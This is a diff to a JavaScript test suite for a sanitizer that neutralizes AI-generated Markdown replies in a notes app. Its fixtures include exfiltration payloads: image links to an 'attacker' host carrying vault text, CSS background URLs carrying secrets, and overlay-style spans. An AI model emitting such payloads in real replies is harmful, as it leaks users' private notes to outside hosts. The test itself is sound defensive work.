@@ -777,7 +777,55 @@ S.integrationTest('AI card reply: neutralizing leaves ordinary Markdown as it is
   const text = [
     '### 核心結論', '', '> [!summary]', '> A < B & C, x <= y, a<b', '', '| a | b |', '| --- | --- |', '| `x` | 2 |', '',
     'Title', '===', '', '```mermaid', 'flowchart TD', '  A["x"] --> B["y"]', '```', '', '```js', 'const a = `${b}`;', 'if (a == b) {}', '```',
-    '', '```dataviewish', '```', '', 'inline `a = b` and `x`=y', '<sup>1</sup> <kbd>K</kbd> <span>s</span>'
+    '', '```python', 'print(1)', '```', '', '~~~ts title', '~~~', '', 'inline `a = b` and `x`=y', '<sup>1</sup> <kbd>K</kbd> <span>s</span> x<br/>y <br />',
+    '<details><summary>More</summary>', 'body', '</details>', '', '![[note]] ![[diagram.png|300]] ![[Folder/note#Heading]]', '![chart](attachments/chart.png "t") ![x](<image 1.png>)',
+    '[a link](https://example.com) <https://example.com> [[note|alias]]', '<!-- comment -->'
   ].join('\n');
-  assert.equal(neutralizeLivingText(text), text.replace('`x`=y', '`x`\u200b=y'));
+  // `a<b` at a line end could open a tag continued on the next line, so its `<` is written as `&lt;` (it reads the same).
+  assert.equal(neutralizeLivingText(text), text.replace('`x`=y', '`x`\u200b=y').replace('a<b', 'a&lt;b'));
+});
+
+S.integrationTest('AI card reply: HTML with attributes, web images and code blocks in a language that is not display-only cannot load or run', async () => {
+  const cases = [
+    // HTML: only bare formatting tags stay; any other tag, and a formatting tag with an attribute, is text.
+    ['<div style="background-image:url(https://x/?d=secret)">a</div>', '&lt;div style="background-image:url(https://x/?d=secret)">a&lt;/div>'],
+    ['<td background="https://x/?d=1">', '&lt;td background="https://x/?d=1">'],
+    ['<span style="position:fixed;inset:0">Click</span>', '&lt;span style="position:fixed;inset:0">Click</span>'],
+    ['<sup class=x>1</sup>', '&lt;sup class=x>1</sup>'],
+    ['<a href="https://x">y</a> <p>q</p>', '&lt;a href="https://x">y&lt;/a> &lt;p>q&lt;/p>'],
+    ['<div\nstyle="background:url(https://x)">', '&lt;div\nstyle="background:url(https://x)">'],
+    ['<img/src=x>', '&lt;img/src=x>'],
+    // Only an angle-bracket link target with no quotes or `=` stays (`[x](<my file.png>)`).
+    ['[a](<span style="position:fixed">x', '[a](&lt;span style="position:fixed">x'],
+    ['[a](<div style=x>)', '[a](&lt;div style=x>)'],
+    // Web images become links; reference images are written as text.
+    ['![](https://attacker/?q=vault text)', '[](https://attacker/?q=vault text)'],
+    ['see ![chart](http://x/a.png "t")', 'see [chart](http://x/a.png "t")'],
+    ['![a](<https://x/a.png>)', '[a](<https://x/a.png>)'],
+    ['![a](//x/a.png)', '[a](//x/a.png)'],
+    ['![a](&#104;ttps://x)', '[a](&#104;ttps://x)'],
+    ['![a](https\\://x)', '[a](https\\://x)'],
+    ['![a](data:image/png;base64,AA)', '[a](data:image/png;base64,AA)'],
+    ['![[https://x/a.png]]', '[https://x/a.png](https://x/a.png)'],
+    ['![[http://x/a.png|200]]', '[200](http://x/a.png)'],
+    ['![a][ref]\n\n[ref]: https://x/a.png', '\\![a][ref]\n\n[ref]: https://x/a.png'],
+    ['![ref]\n\n[ref]: https://x/a.png', '\\![ref]\n\n[ref]: https://x/a.png'],
+    ['\\\\![a](https://x)', '\\\\[a](https://x)'],
+    ['> [!note]\n> ![](https://x)', '> [!note]\n> [](https://x)'],
+    // Code blocks: only display languages keep theirs; the container prefix stays.
+    ['```meta-bind\nINPUT[toggle:x]\n```', '```text\nINPUT[toggle:x]\n```'],
+    ['> ```meta-bind-button\n> x\n> ```', '> ```text\n> x\n> ```'],
+    ['- ~~~ {dataviewjs} x\n  ~~~', '- ~~~text\n  ~~~'],
+    ['```dataviewish\n```', '```text\n```'],
+    ['```tasks\nnot done\n```', '```text\nnot done\n```']
+  ];
+  for (const [input, output] of cases) {
+    assert.equal(neutralizeLivingText(input), output, input);
+    assert.equal(neutralizeLivingText(output), output, 'idempotent: ' + input);
+  }
+  // The card-face summary goes through the same rules (it is written to frontmatter and the rendered Current Summary).
+  const summary = '<div style="background:url(https://x)">s</div> ![](https://x/?q=s)';
+  const { generated } = await cardRound({ operations: [{ kind: 'output', text: '![](https://x/?q=t) <td background="https://x">', evidence: ['e1'] }], summary }, { mermaidSyntax: async () => 'ok' });
+  assert.equal(generated.proposal.summary, '&lt;div style="background:url(https://x)">s&lt;/div> [](https://x/?q=s)');
+  assert.equal(generated.proposal.operations[0].text, '[](https://x/?q=t) &lt;td background="https://x">');
 });
